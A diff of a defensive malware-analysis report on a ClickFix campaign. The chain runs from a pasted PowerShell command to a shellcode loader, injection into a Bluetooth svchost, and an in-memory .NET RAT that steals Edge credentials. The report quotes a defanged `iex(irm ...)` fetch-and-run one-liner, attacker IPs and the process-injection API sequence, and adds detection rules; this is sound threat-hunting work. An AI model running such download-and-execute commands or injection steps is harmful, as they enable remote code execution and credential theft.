@@ -13,9 +13,18 @@ tags: [clickfix, process-injection, rat, delivery-chain, windows, donut, clr]
 
 ## TL;DR
 
-- Defender recorded a remote thread into the Bluetooth service's `svchost.exe`, followed by an in-memory .NET assembly named `sub00`.
-- The shellcode unpacks a native injector, which injects a second binary into a Bluetooth service `svchost`
-- Post-exploitation: screenshots, Edge credential access, more in-memory .NET loads
+- A Win+R ClickFix paste runs a PowerShell shellcode runner that pulls a Donut-class loader (`s_enterprise`) and unpacks a native MinGW injector (`mod_s_enterprise`).
+- The injector downloads `student_s.bin` and creates a remote thread inside the Bluetooth service's `svchost.exe`, loading an in-memory .NET assembly (`sub00`).
+- Post-exploitation telemetry recorded screenshots, Edge DPAPI credential access, and additional unbacked CLR loads with no disk writes.
+- Sandbox detonation of `student_s.bin` contacted `91.92.243[.]161:3038` with ~28 MB outbound.
+
+```
+CLASS   : ClickFix loader -> in-memory CLR RAT
+VECTOR  : Win+R paste -> PowerShell iex(irm)
+IMPLANT : Donut-class loader -> native injector -> CLR assembly (sub00)
+C2      : 91.92.243[.]161:3038 (sandbox-observed)
+IMPACT  : Screenshots, Edge DPAPI credential access, in-memory .NET execution
+```
 
 ## Attack Chain
 
@@ -30,29 +39,43 @@ Win+R paste: PowerShell one-liner around iex(irm hxxp://158.94.211[.]77/?sid=<ra
   → CLR assembly sub00 → C2
 ```
 
-## What happened
+## Analysis
 
-The lure had the user press Win+R and paste a PowerShell one-liner built around `iex(irm hxxp://158.94.211[.]77/?sid=<random>)`. What comes back is a stock shellcode runner: download `s_enterprise` from a second IP, allocate executable memory, run it.
+### 1. ClickFix paste and raw x64 loader
 
-`s_enterprise` has no PE header and looks like noise to `file` and FLOSS, so I opened it in Ghidra. It's a loader that unpacks a native payload, Donut-class behavior, though I didn't recover enough to say which builder made it. The payload is `mod_s_enterprise`, a MinGW-built injector that downloads `enterprise/student_s.bin` and targets `svchost.exe`.
+The lure had the user press Win+R and paste a PowerShell one-liner built around `iex(irm hxxp://158.94.211[.]77/?sid=<random>)`. The response is a stock shellcode runner that downloads `s_enterprise` from `158.94.211[.]76`, allocates executable memory, and jumps into it.
 
-Defender logged the rest. First an unbacked CLR module load, then a `CreateRemoteThreadApiCall` into `svchost.exe -k BthAppGroup -p -s BluetoothUserService`, then a second CLR assembly, `sub00`, loading inside that svchost. After that, `ScreenshotTaken`, Edge DPAPI credential access, and more unbacked CLR loads with no disk writes. The Bluetooth service looks like a convenient hiding spot rather than anything purposeful: nothing the implant did afterward was Bluetooth-specific.
+`s_enterprise` has no PE header and returned nothing useful from `file` or FLOSS. Disassembling the raw x64 in Ghidra showed a PEB walk via `GS:[0x30]`, hashed export resolution, and a context structure that copies an unpacked payload into a buffer before wiping both buffers—Donut-class loader behavior, though without a recovered config to name the exact builder.
 
-Sandbox detonation of `student_s.bin` reached `91.92.243[.]161:3038` with about 28MB outbound, tagged RAT / C2. The outbound volume is from the sandbox. The transferred content and victim-host activity remain unverified.
+### 2. Native injector into Bluetooth `svchost.exe`
 
-## How I know
+The unpacked payload is `mod_s_enterprise`, a MinGW-built injector. `capa` flagged `VirtualAllocEx`, `WriteProcessMemory`, `CreateRemoteThread`, `OpenProcess`, `AdjustTokenPrivileges`, and `WinHttp*`, while UTF-16LE strings named `svchost.exe`, the payload host, and `enterprise/student_s.bin`.
 
-- **`s_enterprise` is a Donut-class loader.** `file` and FLOSS got nowhere, so I disassembled the raw x64 in Ghidra: a PEB walk via `GS:[0x30]`, export parsing with name hashing, and a context structure used to copy a payload into a buffer before both buffers get wiped. Medium: the behavior matches Donut, but I never recovered a config, so I can't name the builder.
-- **`mod_s_enterprise` is the injector.** capa hits on `VirtualAllocEx`, `WriteProcessMemory`, `CreateRemoteThread`, `OpenProcess`, `AdjustTokenPrivileges` and `WinHttp*`, plus UTF-16LE strings naming `svchost.exe`, the payload host and `enterprise/student_s.bin`. High.
-- **`student_s.bin` is native, not managed.** `ilspycmd` finds no managed metadata. It's a plain PE32+ x64, and its only notable string is `sub00`, alone in `.data`. High.
-- **`sub00` is the in-memory CLR implant.** Defender logged a CLR assembly named `sub00` loading in the injected svchost, matching the string in `student_s.bin`. High for the link. Open: how the binary hosts the CLR, which I never confirmed from the imports I captured.
-- **The C2 address.** It comes from the sandbox run, not from the victim host. Hunt for matching connections in `DeviceNetworkEvents`. File or transfer telemetry would be needed to identify any data sent.
+`student_s.bin` is a native PE32+ x64 binary (`ilspycmd` found no managed metadata) whose only notable string is `sub00` alone in `.data`. Defender telemetry captured the injection and follow-on activity:
+
+```
+1. Unbacked CLR module load (jq5ksud0)
+2. CreateRemoteThreadApiCall -> svchost.exe -k BthAppGroup -p -s BluetoothUserService
+3. In-memory CLR assembly load: sub00
+4. ScreenshotTaken + Edge DPAPI credential access + additional unbacked CLR loads
+```
+
+Nothing observed afterward was Bluetooth-specific—`BluetoothUserService` appears to be an opportunistic hiding spot.
+
+### 3. Sandbox C2 behavior
+
+Detonating `student_s.bin` in a sandbox produced traffic to `91.92.243[.]161:3038` tagged RAT/C2 with roughly 28 MB outbound. Because that IP and volume come from the sandbox rather than victim telemetry, hunt `DeviceNetworkEvents` for matching connections to confirm host-level impact.
+
+## Open Questions
+
+- **Loader builder & CLR hosting:** No Donut config was recovered from `s_enterprise`, and the exact mechanism `student_s.bin` uses to host the CLR wasn't confirmed from its captured imports.
+- **Victim-host exfiltration:** The 28 MB outbound transfer to `91.92.243[.]161:3038` was observed only in the sandbox; transferred content and victim-host C2 activity remain unverified.
 
 ## Detection
 
-- A PowerShell command line with both `iex` and `irm` and a bare-IP URL is the paste itself, the earliest point to catch this chain. Win+R also leaves it in the `RunMRU` registry key.
-- A remote thread created in `svchost.exe -k BthAppGroup` by a non-system account. Defender logged it as `CreateRemoteThreadApiCall`.
-- An unbacked CLR module load inside that `svchost.exe` is rare and worth an alert on its own.
+- **Bare-IP PowerShell ClickFix paste:** PowerShell command lines combining `iex` and `irm` against a bare-IP URL (also check the `RunMRU` registry key for Win+R pastes).
+- **Remote thread into Bluetooth `svchost`:** `CreateRemoteThreadApiCall` targeting `svchost.exe -k BthAppGroup` from a non-SYSTEM account.
+- **Unbacked CLR load in `svchost.exe`:** Any unbacked .NET assembly loading inside `svchost.exe` is rare and high-signal on its own.
 
 ## ATT&CK
 
